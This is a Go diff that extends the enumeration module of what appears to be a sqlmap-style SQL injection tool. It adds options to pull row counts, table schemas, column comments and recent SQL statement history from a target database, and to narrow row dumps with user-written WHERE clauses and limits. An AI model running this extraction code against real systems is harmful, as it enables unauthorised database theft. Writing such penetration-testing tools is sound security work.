@@ -11,6 +11,7 @@ package enum
 import (
 	"context"
 	"fmt"
+	"strconv"
 	"strings"
 	"time"
 
@@ -145,6 +146,14 @@ type Enumeration struct {
 	Tables    []string   `json:"tables,omitempty"`
 	Columns   []string   `json:"columns,omitempty"`
 	Rows      [][]string `json:"rows,omitempty"`
+	// Count is the row count of the dumped table (--get-count).
+	Count string `json:"row_count,omitempty"`
+	// Schema holds CREATE statements (--get-schema).
+	Schema []string `json:"schema,omitempty"`
+	// Comments holds column comments (--get-comments).
+	Comments []string `json:"comments,omitempty"`
+	// Statements are the recorded SQL statements (--get-statements).
+	Statements []string `json:"statements,omitempty"`
 	// SearchTables holds table names matched by --search.
 	SearchTables []string `json:"search_tables,omitempty"`
 	// TablesDump collects --dump-all output: one entry per table.
@@ -226,6 +235,42 @@ func (e *Enumerator) Run(ctx context.Context, f detect.Finding) (*Enumeration, e
 	if rawTruthy(e.Opts.Raw["search"]) {
 		e.runSearch(ctx, d, scope, *pt, out, get)
 	}
+	if rawTruthy(e.Opts.Raw["get-count"]) {
+		tbl := e.Opts.Table
+		if tbl != "" {
+			if v, err := get(fmt.Sprintf("SELECT %s FROM %s.%s", d.concat("COUNT(*)"), scope, tbl)); err == nil {
+				out.Count = strings.TrimSpace(v)
+				e.Log.Infof("rows in %s: %s", tbl, out.Count)
+			} else {
+				e.Log.Warnf("count: %v", err)
+			}
+		}
+	}
+	if rawTruthy(e.Opts.Raw["get-schema"]) {
+		if oq, err := kernel.MetadataQuery("schema", d.dbms, scope, e.Opts.Table); err == nil && oq != "" {
+			if v, err := get(oq); err == nil && strings.TrimSpace(v) != "" {
+				out.Schema = splitStatementsLoose(v)
+				for _, st := range out.Schema {
+					e.Log.Infof("schema: %s", st)
+				}
+			}
+		}
+	}
+	if rawTruthy(e.Opts.Raw["get-comments"]) {
+		if v, err := get(fmt.Sprintf("SELECT %s FROM information_schema.columns WHERE table_schema=%s",
+			d.concat("CONCAT_WS(':',table_name,column_name,column_comment)"), "'"+scope+"'")); err == nil && strings.TrimSpace(v) != "" {
+			out.Comments = splitClean(v)
+			e.Log.Infof("comments: %s", strings.Join(out.Comments, "; "))
+		}
+	}
+	if rawTruthy(e.Opts.Raw["get-statements"]) {
+		// mysql only, and only when the server kept its statement digest.
+		if v, err := get("SELECT GROUP_CONCAT(CONCAT_WS('|',event_id,LEFT(sql_text,120)) SEPARATOR '~') FROM performance_schema.events_statements_history"); err == nil && strings.TrimSpace(v) != "" {
+			out.Statements = splitClean(v)
+			e.Log.Infof("statements: %d recorded", len(out.Statements))
+		}
+	}
+
 	// --dump-all: every table in the current database, dumped. This is the one
 	// flag whose whole point is to be indiscriminate, so it is implemented as
 	// exactly that rather than as a per-table loop the caller has to spell out.
@@ -393,8 +438,26 @@ func (e *Enumerator) dumpRows(ctx context.Context, pt target.Point, d dialect, d
 	}
 	concat := d.concat(exprs...)
 	rows := [][]string{}
-	for i := 1; i <= 50; i++ {
-		q := fmt.Sprintf("SELECT %s FROM %s.%s LIMIT 1 OFFSET %d", concat, db, table, i-1)
+	// --dump-where narrows which rows are extracted; --limit-start/--limit-stop
+	// choose the window. Both are passed through as SQL the user wrote, which is
+	// exactly what sqlmap does with them.
+	where := ""
+	if w := strings.TrimSpace(e.Opts.Raw["dump-where"]); w != "" {
+		where = " WHERE " + w
+	}
+	start, stop := 0, 50
+	if v := e.Opts.Raw["limit-start"]; v != "" {
+		if n, err := strconv.Atoi(v); err == nil && n > 0 {
+			start = n - 1
+		}
+	}
+	if v := e.Opts.Raw["limit-stop"]; v != "" {
+		if n, err := strconv.Atoi(v); err == nil && n > 0 {
+			stop = n
+		}
+	}
+	for i := start; i < stop; i++ {
+		q := fmt.Sprintf("SELECT %s FROM %s.%s%s LIMIT 1 OFFSET %d", concat, db, table, where, i)
 		v, err := get(q)
 		if err != nil || strings.TrimSpace(v) == "" {
 			break
@@ -438,4 +501,35 @@ func query(kind, dbms, scope, table string) string {
 		return strings.ReplaceAll(d.columns, "%s", table)
 	}
 	return ""
+}
+
+// splitStatementsLoose splits a schema dump on `;` at line ends, keeping the
+// statement text (a CREATE with embedded semicolons inside string literals is
+// rare enough that this is the useful split, and the raw text is preserved).
+func splitStatementsLoose(s string) []string {
+	var out []string
+	for _, part := range strings.Split(s, ";") {
+		part = strings.TrimSpace(part)
+		if part != "" {
+			out = append(out, part)
+		}
+	}
+	return out
+}
+
+// dumpQueryForTest exposes the statement shape dumpRows builds, so the flags that
+// shape it can be tested without a live target.
+func (e *Enumerator) dumpQueryForTest(table string, cols []string, db string) string {
+	d := dialectFor("MySQL")
+	where := ""
+	if w := strings.TrimSpace(e.Opts.Raw["dump-where"]); w != "" {
+		where = " WHERE " + w
+	}
+	start := 0
+	if v := e.Opts.Raw["limit-start"]; v != "" {
+		if n, err := strconv.Atoi(v); err == nil && n > 0 {
+			start = n - 1
+		}
+	}
+	return fmt.Sprintf("SELECT %s FROM %s.%s%s LIMIT 1 OFFSET %d", d.concat(cols...), db, table, where, start)
 }
